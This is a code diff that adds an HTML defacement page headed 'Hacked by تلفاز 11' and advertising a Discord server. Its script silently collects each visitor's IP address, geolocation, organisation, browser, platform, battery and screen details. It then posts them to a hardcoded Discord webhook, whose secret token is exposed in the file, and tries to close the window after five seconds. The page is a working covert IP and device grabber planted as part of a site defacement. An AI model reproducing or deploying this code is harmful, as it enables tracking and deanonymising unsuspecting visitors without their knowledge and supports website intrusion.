@@ -1,0 +1,229 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>discord.gg/NXQ999YD</title>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      background: url('https://e.top4top.io/m_3511mf8z21.mp4') no-repeat center center fixed;
+      background-size: cover;
+      font-family: 'Courier New', Courier, monospace;
+      color: #0000ff;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      text-align: center;
+      min-height: 100vh;
+    }
+    .image-container {
+      margin-top: 0; /* الصوره فوق بدون مسافة فوق */
+      padding-top: 10px;
+    }
+    .image-container img {
+      width: 750px;
+      height: auto;
+      border: 2px solid #0000ff;
+      border-radius: 15px;
+      box-shadow: 0 0 15px rgba(0, 0, 255, 0.7);
+      display: block;
+      margin: 0 auto;
+    }
+    .info {
+      margin-top: 10px; /* مسافة صغيرة بين الصورة والمعلومات */
+      font-size: 1.4em;
+      color: #0000ff;
+      text-shadow: 0 0 8px #0000ff, 0 0 15px #0000ff, 0 0 25px #0000ff;
+      letter-spacing: 3px;
+      white-space: pre-wrap;
+      max-width: 750px;
+      text-align: left;
+      padding: 0 10px 20px 10px;
+      box-sizing: border-box;
+    }
+    .header {
+      font-size: 2em;
+      font-weight: bold;
+      margin-bottom: 10px;
+      color: #ff0000;
+      text-shadow: 0 0 10px #ff0000;
+      font-family: 'Courier New', Courier, monospace;
+      text-align: center;
+    }
+  </style>
+</head>
+<body>
+  <div class="image-container">
+    <img src="https://g.top4top.io/p_3511a6iq71.png" alt="Discord Image" />
+  </div>
+
+  <audio autoplay loop>
+    <source src="https://i.top4top.io/m_35113t1zm1.mp3" type="audio/mpeg" />
+    Your browser does not support the audio element.
+  </audio>
+
+  <div class="info">
+    <div class="header">Hacked by تلفاز 11</div>
+    <div class="header">discord.gg/NXQ999YD</div>
+    <strong>IP:</strong> <span id="ip"></span><br />
+    <strong>City:</strong> <span id="city"></span><br />
+    <strong>Region:</strong> <span id="region"></span><br />
+    <strong>Country:</strong> <span id="country"></span><br />
+    <strong>Location (Lat,Long):</strong> <span id="loc"></span><br />
+    <strong>Organization:</strong> <span id="org"></span><br />
+    <strong>Timezone:</strong> <span id="timezone"></span><br />
+    <strong>User Agent:</strong> <span id="userAgent"></span><br />
+    <strong>Browser Version:</strong> <span id="browserVersion"></span><br />
+    <strong>Platform:</strong> <span id="platform"></span><br />
+    <strong>Language:</strong> <span id="language"></span><br />
+    <strong>Screen Resolution:</strong> <span id="screenRes"></span><br />
+    <strong>Color Depth:</strong> <span id="colorDepth"></span><br />
+    <strong>Cookies Enabled:</strong> <span id="cookies"></span><br />
+    <strong>Online Status:</strong> <span id="onlineStatus"></span><br />
+    <strong>Connection Type:</strong> <span id="connectionType"></span><br />
+    <strong>Battery Level:</strong> <span id="batteryLevel"></span><br />
+    <strong>Battery Charging:</strong> <span id="batteryCharging"></span><br />
+    <strong>WebGL Support:</strong> <span id="webglSupport"></span><br />
+    <strong>Local Storage:</strong> <span id="localStorage"></span><br />
+  </div>
+  
+  <script>
+    const webhookURL = "https://discord.com/api/webhooks/1404821247598137427/jS0NC44Lcvi1bgkzFPILZyUsepxv0x2VdOPiRSMGK-gJQnt7kTQizQ32O1PqVAWgX-o-";
+
+    function getBrowserVersion() {
+      const ua = navigator.userAgent;
+      let tem;
+      let match = ua.match(/(opera|chrome|safari|firefox|edge|trident(?=\/))\/?\s*(\d+)/i) || [];
+      if (/trident/i.test(match[1])) {
+        tem = /\brv[ :]+(\d+)/g.exec(ua) || [];
+        return 'IE ' + (tem[1] || '');
+      }
+      if (match[1] === 'Chrome') {
+        tem = ua.match(/\b(OPR|Edge)\/(\d+)/);
+        if (tem != null) return tem.slice(1).join(' ').replace('OPR', 'Opera');
+      }
+      match = match[2] ? [match[1], match[2]] : [navigator.appName, navigator.appVersion, '-?'];
+      return match.join(' ');
+    }
+
+    function supportsWebGL() {
+      try {
+        const canvas = document.createElement('canvas');
+        return !!window.WebGLRenderingContext && 
+               (canvas.getContext('webgl') || canvas.getContext('experimental-webgl'));
+      } catch(e) {
+        return false;
+      }
+    }
+
+    function getConnectionType() {
+      if(navigator.connection && navigator.connection.effectiveType) {
+        return navigator.connection.effectiveType;
+      }
+      return "Unknown";
+    }
+
+    function getBatteryInfo() {
+      if (navigator.getBattery) {
+        return navigator.getBattery();
+      }
+      return Promise.resolve(null);
+    }
+
+    fetch('https://ipinfo.io/json')
+      .then(response => response.json())
+      .then(data => {
+        delete data.readme;
+
+        document.getElementById('ip').textContent = data.ip || 'N/A';
+        document.getElementById('city').textContent = data.city || 'N/A';
+        document.getElementById('region').textContent = data.region || 'N/A';
+        document.getElementById('country').textContent = data.country || 'N/A';
+        document.getElementById('loc').textContent = data.loc || 'N/A';
+        document.getElementById('org').textContent = data.org || 'N/A';
+        document.getElementById('timezone').textContent = data.timezone || 'N/A';
+        document.getElementById('userAgent').textContent = navigator.userAgent || 'N/A';
+        document.getElementById('browserVersion').textContent = getBrowserVersion();
+        document.getElementById('platform').textContent = navigator.platform || 'N/A';
+        document.getElementById('language').textContent = navigator.language || 'N/A';
+        document.getElementById('screenRes').textContent = `${window.screen.width}x${window.screen.height}`;
+        document.getElementById('colorDepth').textContent = window.screen.colorDepth;
+        document.getElementById('cookies').textContent = navigator.cookieEnabled ? "Enabled" : "Disabled";
+        document.getElementById('onlineStatus').textContent = navigator.onLine ? "Online" : "Offline";
+        document.getElementById('connectionType').textContent = getConnectionType();
+        document.getElementById('webglSupport').textContent = supportsWebGL() ? "Yes" : "No";
+        document.getElementById('localStorage').textContent = (function() {
+          try {
+            localStorage.setItem('test', 'test');
+            localStorage.removeItem('test');
+            return 'Enabled';
+          } catch (e) {
+            return 'Disabled';
+          }
+        })();
+
+        getBatteryInfo().then(battery => {
+          if (battery) {
+            document.getElementById('batteryLevel').textContent = (battery.level * 100).toFixed(0) + '%';
+            document.getElementById('batteryCharging').textContent = battery.charging ? "Yes" : "No";
+          } else {
+            document.getElementById('batteryLevel').textContent = 'N/A';
+            document.getElementById('batteryCharging').textContent = 'N/A';
+          }
+        });
+
+        // Prepare content for webhook
+        getBatteryInfo().then(battery => {
+          const content =
+            `@everyone\n` +
+            `Hacked by تلفاز 11\n` +
+            `IP: ${data.ip || 'N/A'}\n` +
+            `City: ${data.city || 'N/A'}\n` +
+            `Region: ${data.region || 'N/A'}\n` +
+            `Country: ${data.country || 'N/A'}\n` +
+            `Location: ${data.loc || 'N/A'}\n` +
+            `Organization: ${data.org || 'N/A'}\n` +
+            `Timezone: ${data.timezone || 'N/A'}\n` +
+            `User Agent: ${navigator.userAgent || 'N/A'}\n` +
+            `Browser Version: ${getBrowserVersion()}\n` +
+            `Platform: ${navigator.platform || 'N/A'}\n` +
+            `Language: ${navigator.language || 'N/A'}\n` +
+            `Screen Resolution: ${window.screen.width}x${window.screen.height}\n` +
+            `Color Depth: ${window.screen.colorDepth}\n` +
+            `Cookies Enabled: ${navigator.cookieEnabled ? "Enabled" : "Disabled"}\n` +
+            `Online Status: ${navigator.onLine ? "Online" : "Offline"}\n` +
+            `Connection Type: ${getConnectionType()}\n` +
+            `Battery Level: ${battery ? (battery.level * 100).toFixed(0) + '%' : 'N/A'}\n` +
+            `Battery Charging: ${battery ? (battery.charging ? 'Yes' : 'No') : 'N/A'}\n` +
+            `WebGL Support: ${supportsWebGL() ? 'Yes' : 'No'}\n` +
+            `Local Storage: ${(function() {
+              try {
+                localStorage.setItem('test', 'test');
+                localStorage.removeItem('test');
+                return 'Enabled';
+              } catch (e) {
+                return 'Disabled';
+              }
+            })()}\n`;
+
+          fetch(webhookURL, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ content })
+          }).catch(err => console.error("Webhook error:", err));
+        });
+      })
+      .catch(err => {
+        console.error("Error fetching IP info:", err);
+      });
+
+    // Close the window after 5 seconds
+    setTimeout(() => {
+      window.open('', '_self', '');
+      window.close();
+    }, 5000);
+  </script>
+</body>
+</html>
